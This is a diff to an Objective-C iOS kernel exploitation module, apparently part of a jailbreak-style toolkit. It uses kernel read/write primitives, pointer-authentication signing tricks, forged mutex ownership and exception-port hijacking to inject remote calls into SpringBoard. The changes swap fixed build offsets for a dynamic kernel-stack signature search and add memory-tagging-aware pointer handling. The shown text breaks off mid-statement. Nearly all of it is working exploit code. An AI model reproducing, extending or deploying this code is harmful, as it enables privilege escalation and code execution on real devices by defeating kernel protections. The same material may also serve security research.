@@ -1,8 +1,12 @@
 #import "duo_milestone.h"
 
-#import "offsets_24a94425.h"
+#import "layout.h"
+#import "krw_private.h"
 
 #import <dlfcn.h>
+#import <stdio.h>
+#import <string.h>
+#import <errno.h>
 #import <mach/arm/thread_status.h>
 #import <mach/mach.h>
 #import <mach/mach_port.h>
@@ -11,16 +15,23 @@
 #import <objc/runtime.h>
 #import <pthread.h>
 #import <stdarg.h>
-#import <stdio.h>
 #import <stdatomic.h>
-#import <sys/proc.h>
-#import <sys/sysctl.h>
 #import <unistd.h>
+
+/* Present in libSystem on iOS, but intentionally omitted from the public SDK. */
+extern kern_return_t mach_vm_allocate(vm_map_t, mach_vm_address_t *,
+                                      mach_vm_size_t, int);
+extern kern_return_t mach_vm_deallocate(vm_map_t, mach_vm_address_t,
+                                        mach_vm_size_t);
+extern kern_return_t mach_vm_write(vm_map_t, mach_vm_address_t, vm_offset_t,
+                                   mach_msg_type_number_t);
+extern kern_return_t mach_vm_read_overwrite(vm_map_t, mach_vm_address_t,
+                                            mach_vm_size_t,
+                                            mach_vm_address_t,
+                                            mach_vm_size_t *);
 
 static NSString *const KRWDuoRCErrorDomain = @"com.0xjohnny.krw.duo-rc";
 
-static const uint64_t kDuoVAMask = 0x3ffffffffffULL;
-static const uint64_t kDuoVASign = 0x20000000000ULL;
 static const uint64_t kDuoTagMask = 0x0f00000000000000ULL;
 static const uint64_t kDuoUserVAMask = 0x7fffffffffULL;
 
@@ -34,10 +45,6 @@ enum {
     RCArmThreadState64KernelSignedPC = 0x4,
     RCArmThreadState64KernelSignedLR = 0x8,
 };
-
-/* Exact 24A94425 stack layout for Cyanide's blocked TRO helper. */
-static const uint64_t kDuoTROStackSlotFromKernelSP = 0x128;
-static const uint64_t kDuoTROMaskFromKernelSP = 0x138;
 
 typedef struct {
     uint64_t x[29];
@@ -70,39 +77,17 @@ typedef struct __attribute__((packed)) {
     RCDuoThreadState state;
 } RCDuoExceptionReply;
 
-/* Internal ARM_SAVED_STATE64 layout consumed by machine_thread_set_state.
- * Keep its authenticated header qword and trailing word intact; only the
- * public register fields are translated into this snapshot. */
-typedef struct {
-    uint32_t flavor;
-    uint32_t reserved;
-    uint64_t x[29];
-    uint64_t fp;
-    uint64_t lr;
-    uint64_t sp;
-    uint64_t pc;
-    uint32_t cpsr;
-    uint32_t trailing;
-    uint64_t far;
-    uint64_t esr;
-    uint64_t jophash;
-} RCDuoSavedState64;
-
-typedef struct {
-    uint32_t flavor;
-    uint32_t reserved;
-    uint64_t x0;
-} RCDuoSavedStateHead;
-
-typedef struct {
-    uint64_t x28;
-    uint64_t fp;
-    uint64_t lr;
-    uint64_t sp;
-    uint64_t pc;
-    uint32_t cpsr;
-    uint32_t trailing;
-} RCDuoSavedStateTail;
+typedef struct __attribute__((packed)) {
+    mach_msg_header_t head;
+    mach_msg_body_t body;
+    mach_msg_port_descriptor_t thread;
+    mach_msg_port_descriptor_t task;
+    uint64_t ndr;
+    uint32_t exception;
+    uint32_t codeCount;
+    uint64_t code[2];
+    uint64_t padding[2];
+} RCDuoDefaultExceptionMessage;
 
 _Static_assert(sizeof(RCDuoThreadState) == 0x110,
                "unexpected ARM_THREAD_STATE64 layout");
@@ -110,17 +95,10 @@ _Static_assert(sizeof(RCDuoExceptionMessage) == 0x160,
                "unexpected exception message layout");
 _Static_assert(sizeof(RCDuoExceptionReply) == 0x13c,
                "unexpected exception reply layout");
-_Static_assert(offsetof(RCDuoSavedState64, x) == 0x8 &&
-               offsetof(RCDuoSavedState64, lr) == 0xf8 &&
-               offsetof(RCDuoSavedState64, pc) == 0x108 &&
-               offsetof(RCDuoSavedState64, cpsr) == 0x110 &&
-               offsetof(RCDuoSavedState64, jophash) == 0x128 &&
-               sizeof(RCDuoSavedState64) == 0x130,
-               "unexpected ARM_SAVED_STATE64 layout");
-_Static_assert(sizeof(RCDuoSavedStateHead) == 0x10 &&
-               sizeof(RCDuoSavedStateTail) == 0x30,
-               "unexpected sparse ARM_SAVED_STATE64 layout");
-
+_Static_assert(offsetof(RCDuoDefaultExceptionMessage, code) == 0x44,
+               "unexpected mach_exception_raise request layout");
+_Static_assert(sizeof(RCDuoDefaultExceptionMessage) == 0x64,
+               "unexpected mach_exception_raise request size");
 static _Atomic int gRCDuoHelperExited;
 static _Atomic int gRCDuoHelperResult;
 static RCDuoWorkerIO *gRCDuoWorkerIO;
@@ -131,7 +109,7 @@ static NSError *RCError(NSInteger code, NSString *message);
 
 /*
  * The forged mutex owner must also be the thread that performs the real
- * lock/unlock wake.  On 24A94425 lck_mtx_lock_slow only carries the waiter
+ * lock/unlock wake. lck_mtx_lock_slow only carries the waiter
  * bit into the acquired lock when the current thread matches the turnstile
  * inheritor.  A different caller can therefore clear an ownerless lock
  * without waking the parked TRO helper.
@@ -210,7 +188,6 @@ static BOOL RCExecutePACSigner(RCDuoPACSigner *signer,
                                uint64_t *signedFirst,
                                uint64_t *signedSecond,
                                NSError **error);
-
 static void RCDuoHelperExitTrampoline(void *rawResult) {
     atomic_store_explicit(&gRCDuoHelperResult, (int)(uintptr_t)rawResult,
                           memory_order_relaxed);
@@ -362,6 +339,10 @@ static BOOL RCRead32(uint64_t address, uint32_t *value,
 }
 
 static BOOL RCReadSessionBegin(NSError **error, NSString *label) {
+    // A 42-bit RemoteCall stays on the verified socket after initialization.
+    // Opening the bulk session would reactivate ANE and can replace an MTE
+    // allocation tag before the kernel next dereferences that object.
+    if (krw_uses_socket_carrier()) return YES;
     if (gRCDuoWorkerIO && gRCDuoWorkerIO->fd >= 0) {
         NSError *workerError = nil;
         if (RCDuoWorkerIOReadSessionBegin(gRCDuoWorkerIO,
@@ -380,6 +361,7 @@ static BOOL RCReadSessionBegin(NSError **error, NSString *label) {
 }
 
 static BOOL RCReadSessionEnd(NSError **error, NSString *label) {
+    if (krw_uses_socket_carrier()) return YES;
     if (gRCDuoWorkerIO && gRCDuoWorkerIO->fd >= 0) {
         NSError *workerError = nil;
         if (RCDuoWorkerIOReadSessionEnd(gRCDuoWorkerIO,
@@ -408,8 +390,14 @@ static BOOL RCWrite64(uint64_t address, uint64_t value,
             workerError.localizedDescription ?: @"unknown"]);
         return NO;
     }
-    int status = krw_kwrite64_observed(address, value);
-    if (status == KRWStatusNotReady)
+    // The null-port helper consumes its socket worker before this final
+    // restore. The main KRW context still owns the same socket carrier. Use
+    // its exact 8-byte store directly instead of first asking for an ANE bulk
+    // session that a 42-bit MTE run intentionally never opened.
+    int status = krw_uses_socket_carrier() ?
+        krw_kwrite64_exact(address, value) :
+        krw_kwrite64_observed(address, value);
+    if (status == KRWStatusNotReady && !krw_uses_socket_carrier())
         status = krw_kwrite64_exact(address, value);
     if (status == KRWStatusOK) return YES;
     if (error) {
@@ -422,6 +410,26 @@ static BOOL RCWrite64(uint64_t address, uint64_t value,
 
 static BOOL RCWriteMonotonicMax64(uint64_t address, uint64_t value,
                                   NSError **error, NSString *label) {
+    // The socket writes the complete caller-supplied word. All Duo call sites
+    // compute that word from a live snapshot, so no unsigned-max ANE load is
+    // needed after the socket becomes active.
+    if (krw_uses_socket_carrier()) {
+        if (gRCDuoWorkerIO && gRCDuoWorkerIO->fd >= 0) {
+            NSError *workerError = nil;
+            if (RCDuoWorkerIOWrite64(gRCDuoWorkerIO, address, value,
+                                     &workerError)) return YES;
+            if (error) *error = RCError(73, [NSString stringWithFormat:
+                @"%@ worker exact write at 0x%016llx failed: %@", label,
+                address, workerError.localizedDescription ?: @"unknown"]);
+            return NO;
+        }
+        int exact = krw_kwrite64_exact(address, value);
+        if (exact == KRWStatusOK) return YES;
+        if (error) *error = RCError(exact, [NSString stringWithFormat:
+            @"%@ exact write at 0x%016llx failed: %@", label, address,
+            krw_last_error().length ? krw_last_error() : @"unknown error"]);
+        return NO;
+    }
     if (gRCDuoWorkerIO && gRCDuoWorkerIO->fd >= 0) {
         NSError *workerError = nil;
         if (RCDuoWorkerIOMax64(gRCDuoWorkerIO, address, value,
@@ -470,32 +478,60 @@ static BOOL RCQuiesceTransport(uint32_t timeoutMs, krw_log_block_t logger,
     return YES;
 }
 
+static uint32_t RCKernelVABits(void) {
+    const KRWDuoRemoteCallOffsets *o =
+        KRWDuoRemoteCallOffsetsForCurrentTarget();
+    return o ? o->kernel_va_bits : 0;
+}
+
 static uint64_t RCCanonicalize(uint64_t value) {
-    value &= kDuoVAMask;
-    if (value & kDuoVASign) value |= ~kDuoVAMask;
+    uint32_t bits = RCKernelVABits();
+    if (bits != 39 && bits != 42) return 0;
+    uint64_t mask = (UINT64_C(1) << bits) - 1;
+    uint64_t sign = UINT64_C(1) << (bits - 1);
+    value &= mask;
+    if (value & sign) value |= ~mask;
     return value;
 }
 
 static BOOL RCIsKernelPointer(uint64_t value) {
-    uint64_t normalized = value | kDuoTagMask;
-    return value != 0 &&
-        (normalized & 0xfffffc0000000000ULL) == 0xfffffc0000000000ULL &&
-        (value & kDuoVASign) != 0;
+    uint32_t bits = RCKernelVABits();
+    uint64_t canonical = RCCanonicalize(value);
+    if (!canonical) return NO;
+    uint64_t top = canonical >> 32;
+    return bits == 39 ?
+        top >= UINT64_C(0xffffffc0) && top <= UINT64_C(0xfffffff0) :
+        top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffeff);
 }
 
 static uint64_t RCPointerForAccess(uint64_t raw) {
-    if (RCIsKernelPointer(raw)) return raw;
     uint64_t canonical = RCCanonicalize(raw);
-    return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
+    return RCKernelVABits() == 42 ?
+        (canonical & ~kDuoTagMask) | (raw & kDuoTagMask) : canonical;
 }
 
 static uint64_t RCDecodeSMRPointer(uint64_t raw) {
-    uint64_t value = raw & kDuoVAMask;
-    if ((value & kDuoVASign) == 0) {
+    uint32_t bits = RCKernelVABits();
+    if (bits == 39) {
+        uint64_t value = RCCanonicalize(raw);
+        const uint64_t smrBit = UINT64_C(2) << 37;
+        const uint64_t compact = UINT64_C(0xffffffffffffc000) & ~smrBit;
+        const uint64_t pointer = UINT64_C(0xffffffffffffffe0) & ~smrBit;
+        if ((value & smrBit) == 0) {
+            if (value) value = (value & compact) | smrBit;
+        } else {
+            value = (value & pointer) | smrBit;
+        }
+        return RCCanonicalize(value);
+    }
+    uint64_t mask = (UINT64_C(1) << 42) - 1;
+    uint64_t sign = UINT64_C(1) << 41;
+    uint64_t value = raw & mask;
+    if ((value & sign) == 0) {
         if (!value) return 0;
-        value = (value & ~0x3fffULL & ~kDuoVASign) | kDuoVASign;
+        value = (value & ~UINT64_C(0x3fff) & ~sign) | sign;
     } else {
-        value &= ~0x1fULL;
+        value &= ~UINT64_C(0x1f);
     }
     uint64_t canonical = RCCanonicalize(value);
     return (canonical & ~kDuoTagMask) | (raw & kDuoTagMask);
@@ -515,102 +551,73 @@ static BOOL RCReadPointer(uint64_t address, uint64_t *value,
     return YES;
 }
 
-static uint32_t RCPIDHash(uint32_t pid) {
-    pid ^= pid >> 16;
-    pid *= UINT32_C(0x7feb352d);
-    pid ^= pid >> 15;
-    pid *= UINT32_C(0x846ca68b);
-    pid ^= pid >> 16;
-    return pid;
+/*
+ * thread_ro points at an allocated array of exception_action objects. XNU
+ * keeps that array for the thread's lifetime, even after a null-port update.
+ * Each selected mask bit chooses one entry. The exact kernel resolver supplies
+ * the entry size in bytes, and the first 8-byte field is the signed port
+ * pointer. A cleared entry has a raw zero port. Preserve a 42-bit allocation
+ * tag on the array address when the socket worker reads those fields.
+ */
+static BOOL RCExceptionActionPortsAreClear(
+    uint64_t rawActions, exception_mask_t masks, uint32_t actionSize,
+    BOOL *portsClear, NSError **error, NSString *label) {
+    if (!portsClear) {
+        if (error) *error = RCError(170,
+            @"missing exception-action state output");
+        return NO;
+    }
+    *portsClear = NO;
+    if (rawActions == 0) {
+        *portsClear = YES;
+        return YES;
+    }
+    uint64_t actions = RCPointerForAccess(rawActions);
+    if (!RCIsKernelPointer(actions) || actionSize < sizeof(uint64_t) ||
+        actionSize > 0x80 || (actionSize & 7u)) {
+        if (error) *error = RCError(170, [NSString stringWithFormat:
+            @"%@ has an invalid action array or entry size", label]);
+        return NO;
+    }
+    for (unsigned type = 1; type < 32; ++type) {
+        if (!(masks & (UINT32_C(1) << type))) continue;
+        uint64_t port = 0;
+        uint64_t offset = (uint64_t)type * actionSize;
+        uint64_t address = 0;
+        if (__builtin_add_overflow(actions, offset, &address) ||
+            !RCRead64(address, &port, error,
+                      [NSString stringWithFormat:
+                          @"%@ action[%u] port", label, type])) {
+            if (error && !*error) *error = RCError(170,
+                @"exception-action address overflow");
+            return NO;
+        }
+        if (port != 0) return YES;
+    }
+    *portsClear = YES;
+    return YES;
 }
 
 static BOOL RCResolveProcByPID(pid_t wanted, uint64_t slide,
                                uint64_t *procOut, NSError **error) {
-    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
-    static uint64_t cachedSlide;
-    static uint64_t cachedDescriptor;
-    uint64_t descriptor = 0;
-    if (cachedSlide == slide && cachedDescriptor != 0) {
-        descriptor = cachedDescriptor;
-    } else {
-        if (!RCRead64(o->pid_hash_descriptor + slide, &descriptor, error,
-                      @"PID hash descriptor")) return NO;
-        cachedDescriptor = descriptor;
-        cachedSlide = slide;
-    }
-
-    unsigned shift = (unsigned)((descriptor >> 48) & 0x3f);
-    if (shift < 32 || shift > 63) {
-        if (error) *error = RCError(21, @"invalid PID hash shift");
-        return NO;
-    }
-    uint64_t mask = UINT64_MAX >> shift;
-    if (mask < 7 || mask > UINT32_MAX || (mask & (mask + 1)) != 0) {
-        if (error) *error = RCError(22, @"invalid PID hash mask");
-        return NO;
-    }
-    uint64_t table = descriptor | UINT64_C(0x00ff000000000000);
-    uint64_t index = RCPIDHash((uint32_t)wanted) & (uint32_t)mask;
-    if (!RCIsKernelPointer(table) || index + 5 > mask) {
-        if (error) *error = RCError(23, @"unsafe PID hash bucket");
-        return NO;
-    }
-
-    uint64_t rawLink = 0;
-    if (!RCRead64(table + index * sizeof(uint64_t), &rawLink, error,
-                  @"PID hash bucket")) return NO;
-    for (unsigned chain = 0; chain < 24 && rawLink; ++chain) {
-        uint64_t link = RCPointerForAccess(rawLink);
-        if (!RCIsKernelPointer(link) || link < o->proc_pid_hash_link) break;
-        uint64_t proc = link - o->proc_pid_hash_link;
-        uint32_t pid = UINT32_MAX;
-        if (!RCRead32(proc + o->proc_pid, &pid, error, @"proc.p_pid")) {
-            return NO;
-        }
-        if (pid == (uint32_t)wanted) {
-            *procOut = proc;
-            return YES;
-        }
-        if (!RCRead64(link, &rawLink, error, @"PID hash next")) return NO;
-    }
-    if (error) *error = RCError(24, [NSString stringWithFormat:
-        @"PID %d was absent from its kernel hash bucket", wanted]);
+    (void)slide;
+    NSString *reason = nil;
+    if (RCDemoResolveProcByPID(wanted, procOut, &reason)) return YES;
+    if (error) *error = RCError(24, reason ?: @"PID lookup failed");
     return NO;
 }
 
 static BOOL RCResolveProcByName(const char *wanted, uint64_t slide,
                                 uint64_t *procOut, pid_t *pidOut,
                                 NSError **error) {
-    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
-    uint64_t raw = 0;
-    if (!wanted || !*wanted ||
-        !RCRead64(o->allproc + slide, &raw, error,
-                  @"allproc.lh_first")) return NO;
-    uint64_t proc = RCPointerForAccess(raw);
-    for (unsigned index = 0; index < 4096 && RCIsKernelPointer(proc);
-         ++index) {
-        char name[17] = {0};
-        uint32_t pid = 0;
-        if (!RCRead(proc + o->proc_name, name, sizeof(name) - 1, error,
-                    @"proc.p_comm") ||
-            !RCRead32(proc + o->proc_pid, &pid, error, @"proc.p_pid")) {
-            return NO;
-        }
-        if (strncmp(name, wanted, sizeof(name) - 1) == 0) {
-            *procOut = proc;
-            if (pidOut) *pidOut = (pid_t)pid;
-            return YES;
-        }
-        if (!RCRead64(proc + o->proc_list_next, &raw, error,
-                      @"proc.p_list.le_next")) return NO;
-        if (!raw) break;
-        uint64_t next = RCPointerForAccess(raw);
-        if (next == proc) break;
-        proc = next;
+    pid_t pid = RCDemoPIDForName(wanted);
+    if (pid <= 1 || !RCResolveProcByPID(pid, slide, procOut, error)) {
+        if (error && !*error) *error = RCError(24,
+            [NSString stringWithFormat:@"process %s was not found", wanted]);
+        return NO;
     }
-    if (error) *error = RCError(24, [NSString stringWithFormat:
-        @"process %s was absent from allproc", wanted]);
-    return NO;
+    if (pidOut) *pidOut = pid;
+    return YES;
 }
 
 static pid_t RCTargetPIDFromArguments(void) {
@@ -665,7 +672,8 @@ static mach_port_t RCCreateExceptionPort(NSError **error) {
 }
 
 static void RCDestroyPort(mach_port_t port) {
-    if (MACH_PORT_VALID(port)) mach_port_destroy(mach_task_self(), port);
+    if (MACH_PORT_VALID(port))
+        mach_port_destruct(mach_task_self(), port, 0, 0);
 }
 
 static BOOL RCWaitException(mach_port_t port, RCDuoExceptionMessage *message,
@@ -695,40 +703,13 @@ static BOOL RCReplyException(RCDuoExceptionMessage *message,
     reply.flavor = ARM_THREAD_STATE64;
     reply.newStateCount = ARM_THREAD_STATE64_COUNT;
     reply.state = *state;
-    kern_return_t kr = mach_msg(&reply.head, MACH_SEND_MSG, sizeof(reply), 0,
-                                MACH_PORT_NULL, MACH_MSG_TIMEOUT_NONE,
-                                MACH_PORT_NULL);
+    kern_return_t kr = mach_msg((mach_msg_header_t *)(void *)&reply,
+        MACH_SEND_MSG, sizeof(reply), 0, MACH_PORT_NULL,
+        MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
     if (kr == KERN_SUCCESS) return YES;
     if (error) *error = RCError(32, [NSString stringWithFormat:
         @"%@ exception reply failed: 0x%x", label, kr]);
     return NO;
-}
-
-static BOOL RCReadSavedStateSparse(uint64_t kernelThread,
-                                   uint64_t *savedStateAddress,
-                                   RCDuoSavedStateHead *head,
-                                   RCDuoSavedStateTail *tail,
-                                   NSError **error, NSString *label) {
-    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
-    uint64_t address = 0;
-    if (!RCReadPointer(kernelThread + o->thread_machine_user_state,
-                       &address, error,
-                       [label stringByAppendingString:@" pointer"]) ||
-        !RCRead(address, head, sizeof(*head), error,
-                [label stringByAppendingString:@" head"]) ||
-        !RCRead(address + offsetof(RCDuoSavedState64, x[28]),
-                tail, sizeof(*tail), error,
-                [label stringByAppendingString:@" tail"])) {
-        return NO;
-    }
-    if (head->flavor != 0x15) {
-        if (error) *error = RCError(94, [NSString stringWithFormat:
-            @"%@ had saved-state flavor 0x%x at 0x%016llx",
-            label, head->flavor, address]);
-        return NO;
-    }
-    *savedStateAddress = address;
-    return YES;
 }
 
 static BOOL RCExceptionIsInjectedGuard(const RCDuoExceptionMessage *message,
@@ -787,11 +768,16 @@ static BOOL RCDyldSlideForAddress(const void *address, intptr_t *slideOut) {
     return NO;
 }
 
-/* Mirror the exact ml_sign_thread_state chain at 0xfffffe000ab85858.
- * The raw PACGA encoding is `pacga x16, x16, x17`. The kernel sequence and
- * bytes were checked in the iPhone19,4 / 24A94425 full-fileset IDA database:
- * 0xfffffe000ab85868 11ec7cd3 through
- * 0xfffffe000ab858a4 019400f9. */
+/*
+ * A failed signal handler can make every cached proc/thread pointer stale.
+ * The old park probe polled thread->machine.user_state after delivery; when
+ * SpringBoard rejected the handler and restarted, that read crossed the
+ * freed thread's new MTE tag and panicked the kernel.  This proof deliberately
+ * has no target read after arming.  Before the first write it verifies the
+ * live PACIA0 signal-pointer convention locally and forces the signer through
+ * a stop/resume so the sampled target key is loaded by a context switch.
+ */
+/* Mirror the ml_sign_thread_state PACGA chain. */
 static uint64_t RCLocalPACGA(uint64_t value, uint64_t modifier) {
     uint64_t result = value;
     __asm__ volatile(
@@ -831,10 +817,10 @@ static uint64_t RCComputeThreadStateJOPHash(
     return RCLocalPACGA(chain, inputs->x17);
 }
 
-static BOOL krw_duo_pac_self_test(uint64_t *signedValue, NSError **error) {
+BOOL krw_duo_pac_self_test(uint64_t *signedValue, NSError **error) {
     if (!krw_duo_remotecall_milestone_is_supported()) {
         if (error) *error = RCError(1,
-            @"RemoteCall PAC self-test requires an exact supported x1 build");
+            @"RemoteCall PAC self-test requires a resolved Duo layout");
         return NO;
     }
     uint64_t value = UINT64_C(0x401);
@@ -888,7 +874,7 @@ static BOOL RCSetThreadState(mach_port_t machThread, uint64_t kernelThread,
 
 /*
  * exception_deliver() marks the target TH_IN_MACH_EXCEPTION before invoking a
- * state-style handler.  On 24A94425, thread_set_state_allowed() applies the
+ * state-style handler. thread_set_state_allowed() applies the
  * cross-process entitlement policy only while that bit is set.  Clearing it
  * immediately before the reply takes the normal no-entitlement exception
  * return path, where XNU authenticates the supplied user pointers and signs
@@ -896,9 +882,8 @@ static BOOL RCSetThreadState(mach_port_t machThread, uint64_t kernelThread,
  * bit again after the reply, so restoring the pre-exception options qword is
  * also the kernel's eventual steady state.
  *
- * The exact branch was verified in the iPhone19,4 / 24A94425 kernel at
- * 0xfffffe000ac6149c..0xfffffe000ac614a4.  Keep the write last, drain the
- * carrier, and reply immediately; no target state read is needed here.
+ * Keep the write last, drain the carrier, and reply immediately. No target
+ * state read is needed here.
  */
 static BOOL RCPrepareCrossProcessExceptionReply(
     uint64_t kernelThread, uint64_t originalOptions,
@@ -922,8 +907,63 @@ static BOOL RCPrepareCrossProcessExceptionReply(
     return YES;
 }
 
+// The blocked helper stack contains the dummy thread_ro pointer and the Mach
+// exception mask supplied by this process. Search a bounded frame area and
+// require one matching pair. The app controls both values, so the result does
+// not depend on a build-specific stack offset.
+static BOOL RCFindTROStackSignature(uint64_t savedState, uint64_t kernelSP,
+                                    uint64_t dummyTro, uint64_t masks,
+                                    uint64_t *troSlot, uint64_t *maskSlot,
+                                    NSError **error) {
+    const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
+    if (o->arm_kernel_saved_state_sp < 0x10) return NO;
+    uint64_t rawFP = 0;
+    if (!RCRead64(savedState + o->arm_kernel_saved_state_sp - 0x10,
+                  &rawFP, error, @"TRO helper saved FP")) return NO;
+    uint64_t fp = RCPointerForAccess(rawFP);
+    for (unsigned frame = 0; frame < 16; ++frame) {
+        if (!RCIsKernelPointer(fp) || fp <= kernelSP ||
+            fp - kernelSP > 0x4000) break;
+        uint64_t spill = fp - 0x48;
+        uint64_t value = 0;
+        if (!RCRead64(spill, &value, error,
+                      @"TRO helper frame spill")) return NO;
+        if (value == dummyTro) {
+            uint64_t foundMask = 0;
+            unsigned matches = 0;
+            for (int32_t delta = -0x20; delta <= 0x20; delta += 8) {
+                uint64_t address = spill + delta;
+                if (address == spill) continue;
+                uint64_t candidate = 0;
+                if (!RCRead64(address, &candidate, error,
+                              @"TRO helper frame mask")) return NO;
+                if (candidate == masks) {
+                    foundMask = address;
+                    ++matches;
+                }
+            }
+            if (matches == 1) {
+                *troSlot = spill;
+                *maskSlot = foundMask;
+                return YES;
+            }
+            if (error) *error = RCError(52,
+                @"TRO frame mask was missing or ambiguous");
+            return NO;
+        }
+        uint64_t previous = 0;
+        if (!RCRead64(fp, &previous, error,
+                      @"TRO helper previous frame")) return NO;
+        uint64_t next = RCPointerForAccess(previous);
+        if (next <= fp) break;
+        fp = next;
+    }
+    if (error) *error = RCError(52, @"TRO stack signature was not found");
+    return NO;
+}
+
 /*
- * Kolbicz Cyanide's TRO dance, specialized for iPhone19,4 / 24A94425.
+ * Kolbicz Cyanide's TRO dance.
  * XNU signs the exception-action pointer for the real thread; we never copy
  * the PAC-bound pointer between thread_ro allocations.
  */
@@ -1247,12 +1287,13 @@ static BOOL RCSetExceptionPortWithTRODance(
     kernelSP = RCPointerForAccess(kernelSP);
     RCLog(logger, @"RC DUO ARM PARKED kstack=0x%016llx sp=0x%016llx",
           kstackAllocation, kernelSP);
-    uint64_t troSlot = kernelSP + kDuoTROStackSlotFromKernelSP;
-    uint64_t maskSlot = kernelSP + kDuoTROMaskFromKernelSP;
+    uint64_t troSlot = 0;
+    uint64_t maskSlot = 0;
     RCLog(logger,
-        @"RC DUO IO phase=stack-signature state=begin tro_slot=0x%016llx mask_slot=0x%016llx",
-        troSlot, maskSlot);
-    if (!RCRead64(troSlot, &savedTro, error, @"TRO helper saved X27") ||
+        @"RC DUO IO phase=stack-signature state=begin mode=dynamic");
+    if (!RCFindTROStackSignature(kstackAllocation, kernelSP, dummyTro, masks,
+                                 &troSlot, &maskSlot, error) ||
+        !RCRead64(troSlot, &savedTro, error, @"TRO helper saved X27") ||
         !RCRead64(maskSlot, &savedMask, error, @"TRO helper saved mask")) {
         goto cleanup;
     }
@@ -1532,15 +1573,19 @@ static void RCDestroyPACSigner(RCDuoPACSigner *signer) {
     if (MACH_PORT_VALID(signer->thread)) {
         kern_return_t kr = thread_terminate(signer->thread);
         if (kr != KERN_SUCCESS) {
+            /* The cooperative thread has SpringBoard's PAC keys. Do not ask
+             * it to return through app-signed frames when termination is
+             * denied. Demo first restores and closes the kernel socket, then
+             * process exit reclaims this local thread without a user return. */
             fprintf(stderr,
-                "RC DUO PAC cleanup quarantined=1 thread_terminate=0x%x\n",
+                "RC DUO PAC cleanup retained=1 scope=local-process thread_terminate=0x%x\n",
                 kr);
             return;
         }
         mach_port_deallocate(mach_task_self(), signer->thread);
     } else if (signer->cooperativeCreated) {
         fprintf(stderr,
-            "RC DUO PAC cleanup quarantined=1 unpublished_thread=1\n");
+            "RC DUO PAC cleanup retained=1 scope=local-process unpublished_thread=1\n");
         return;
     }
     RCDestroyPort(signer->exceptionPort);
@@ -2064,11 +2109,6 @@ static BOOL RCDuoRemoteDispatch(
         targetFunction, next.state.x[0], next.exception,
         next.codeCount >= 2 ? next.code[1] : 0, valid);
     if (!valid) {
-        RCLog(logger,
-            @"RC DUO INVALID_DETAIL call=%@ pc=0x%016llx lr=0x%016llx sp=0x%016llx x1=0x%016llx x2=0x%016llx x16=0x%016llx x17=0x%016llx flags=0x%x",
-            label, next.state.pc, next.state.lr, next.state.sp,
-            next.state.x[1], next.state.x[2], next.state.x[16],
-            next.state.x[17], next.state.flags);
         if (error) *error = RCError(161, [NSString stringWithFormat:
             @"remote call %@ did not reach the return sentinel", label]);
         return NO;
@@ -2094,9 +2134,12 @@ static uint64_t RCDuoClass(RCDuoPACSigner *signer, const char *name) {
 }
 
 static uint64_t RCDuoSelector(RCDuoPACSigner *signer, const char *name) {
+    union { SEL selector; uintptr_t raw; } value = {
+        .selector = sel_registerName(name),
+    };
     uint64_t target = 0;
     (void)RCDuoTranslateSharedCacheAddress(
-        signer, (uint64_t)(uintptr_t)sel_registerName(name), NO,
+        signer, value.raw, NO,
         &target, NULL, [NSString stringWithFormat:@"selector:%s", name]);
     return target;
 }
@@ -2471,10 +2514,14 @@ static BOOL RCDuoEnableNoPtrauthThreadState(
 static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
                                void (^progress)(NSInteger),
                                krw_log_block_t logger, NSError **error) {
-    static const char *const requestedTargetName = "SpringBoard";
+    if (gRCDuoWorkerIOQuarantined) {
+        if (error) *error = RCError(2,
+            @"a previous Duo call retained unsafe kernel state; reboot required");
+        return NO;
+    }
     if (!krw_duo_remotecall_milestone_is_supported()) {
         if (error) *error = RCError(1,
-            @"RemoteCall milestone requires an exact supported x1 build");
+            @"RemoteCall requires a resolved Duo layout");
         return NO;
     }
     // An arm64 slice can execute PACIA as a no-op on this device. Reject it
@@ -2484,11 +2531,15 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
         if (error) *error = RCError(2, @"KRW is not initialized");
         return NO;
     }
+    if (!krw_uses_socket_carrier()) {
+        if (error) *error = RCError(2,
+            @"42-bit RemoteCall requires the verified socket carrier");
+        return NO;
+    }
     KRWInfo info = krw_info();
-    // Run 49 proved the complete queued handoff with a foreground worker on
-    // owned threads. The capability bit describes the controller's local
-    // carrier and remains unset. Require the authenticated live worker here
-    // so every read, write, and quiesce in this call uses that carrier.
+    // The controller and worker must use the same boot addresses. Require the
+    // authenticated live worker here so each read, write, and quiesce in this
+    // call reaches the worker session selected during its initialization.
     if (!gRCDuoWorkerIO || gRCDuoWorkerIO->fd < 0 ||
         gRCDuoWorkerIO->pendingScriptSequence ||
         gRCDuoWorkerIO->slide != info.kernelSlide ||
@@ -2497,35 +2548,16 @@ static BOOL RCRunDuoRemoteCall(const RCDuoAnimSpeedOptions *animOptions,
             @"Duo RemoteCall requires an authenticated worker I/O session on this boot");
         return NO;
     }
-    if (!(info.capabilities & KRWCapabilityArbitraryMappedRead) ||
-        !(info.capabilities & KRWCapabilityArbitraryMappedWrite)) {
-        if (error) *error = RCError(3, @"mapped kernel read/write unavailable");
-        return NO;
-    }
-
     const KRWDuoRemoteCallOffsets *o = &kKRWDuoRemoteCallOffsetsCurrent;
     NSError *operationError = nil;
+    NSString *taskReason = nil;
     mach_port_t selfThreadMach = MACH_PORT_NULL;
     mach_port_t dummyThreadMach = MACH_PORT_NULL;
     mach_port_t exceptionPort = MACH_PORT_NULL;
     uint64_t selfProc = 0, selfTask = 0, selfThread = 0;
     uint64_t targetProc = 0, targetTask = 0, targetThread = 0, targetTro = 0;
-    uint64_t targetListHead = 0;
+    uint64_t targetListHead = 0, targetPrev = 0;
     uint32_t targetCtid = 0;
-    NSArray<NSString *> *processArguments =
-        NSProcessInfo.processInfo.arguments;
-    unsigned requestedThreadIndex = 0;
-    BOOL logTargetThreads =
-        [processArguments containsObject:@"--rc-log-threads"];
-    NSUInteger threadArgIndex =
-        [processArguments indexOfObject:@"--rc-thread-index"];
-    if (threadArgIndex != NSNotFound &&
-        threadArgIndex + 1 < processArguments.count) {
-        NSInteger value =
